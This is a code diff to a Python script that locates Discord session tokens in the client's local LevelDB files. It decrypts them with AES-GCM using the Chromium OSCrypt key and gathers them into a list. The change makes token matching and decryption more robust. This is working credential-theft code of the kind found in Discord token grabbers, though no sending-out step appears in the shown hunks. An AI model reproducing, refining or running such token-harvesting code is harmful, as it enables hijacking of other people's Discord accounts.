@@ -48,7 +48,7 @@ except ImportError:  # pragma: no cover
     sys.exit("Missing dependency: run 'pip install cryptography' first.")
 
 VARIANTS = ("discord", "discordptb", "discordcanary")
-ENC_RE = re.compile(rb"dQw4w9WgXcQ:[A-Za-z0-9+/=]{20,}")
+ENC_RE = re.compile(rb"dQw4w9WgXcQ:[A-Za-z0-9+/]{20,}={0,2}")
 LEGACY_RE = re.compile(rb"(?:mfa\.[\w-]{84}|[\w-]{24,}\.[\w-]{6}\.[\w-]{27,})")
 
 
@@ -122,11 +122,11 @@ def collect_from_dir(ldb_dir: str, key: bytes) -> list[dict]:
             if match in seen:
                 continue
             seen.add(match)
-            blob = base64.b64decode(match[len(b"dQw4w9WgXcQ:"):])
-            if blob[:3] == b"v10":  # Chromium OSCrypt version prefix
-                blob = blob[3:]
-            nonce, ciphertext = blob[:12], blob[12:]
             try:
+                blob = base64.b64decode(match[len(b"dQw4w9WgXcQ:"):])
+                if blob[:3] == b"v10":  # Chromium OSCrypt version prefix
+                    blob = blob[3:]
+                nonce, ciphertext = blob[:12], blob[12:]
                 token = AESGCM(key).decrypt(nonce, ciphertext, None).decode("utf-8")
                 found.append({"source": source, "kind": "decrypted", "token": token})
             except Exception:  # noqa: BLE001 - wrong key / malformed entry
